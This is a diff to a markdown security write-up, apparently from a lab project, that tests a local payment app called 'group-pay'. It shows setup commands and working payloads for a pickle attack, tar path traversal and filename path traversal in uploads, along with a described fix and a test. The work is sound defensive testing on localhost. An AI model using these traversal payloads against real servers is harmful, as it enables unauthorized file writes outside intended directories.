@@ -2,8 +2,6 @@
 
 ## Setup
 
-Old code in its own folder, one server per terminal:
-
 ```bash
 # after Task 6, for attacks 1 and 3
 mkdir -p /tmp/grouppay-old
@@ -19,8 +17,6 @@ git -C ~/git/group-pay archive 7289221 | tar -x -C /tmp/grouppay-starter
 cd /tmp/grouppay-starter
 ~/git/group-pay/.venv/bin/uvicorn app.main:app --port 8008
 ```
-
-The attacks run from `/tmp`.
 
 ## Attack 1 - Pickle runs code
 
@@ -53,8 +49,6 @@ HACKED
 
 ## Attack 2 - Tar writes outside `uploads/`
 
-Works with Python 3.13 and with the versions from the task sheet (Python 3.9.6, FastAPI 0.128.8, uvicorn 0.39.0).
-
 ```bash
 echo HACKED > innocent.txt
 tar -cPf evil.tar --transform='s|innocent.txt|../../../../../../../../tmp/grouppay-tar-proof|' innocent.txt
@@ -78,8 +72,6 @@ HACKED
 
 ## Attack 3 - Filename writes outside `uploads/`
 
-Since Task 5 the file needs a PNG or JPEG name and signature, so `evil.png` is a PNG signature followed by `HACKED`.
-
 ```bash
 printf '\x89PNG\r\n\x1a\nHACKED\n' > evil.png
 curl -X POST localhost:8007/api/groups/1/receipt -F "file=@evil.png;filename=../../../../../../../../tmp/grouppay-traversal-proof.png"
@@ -91,7 +83,7 @@ HACKED
 
 **Result:** 200, and the file landed in `/tmp` instead of `uploads/`.
 
-**Fix:** the server creates a random name and picks `.png` or `.jpg` from the file signature. The same request still gets 200, but the file stays in `uploads/`.
+**Fix:** the server creates a random name and picks `.png` or `.jpg` from the file signature.
 
 **Test:** `test_filename_traversal_ignored` in [test_dangerous_inputs.py](../tests/test_dangerous_inputs.py)
 
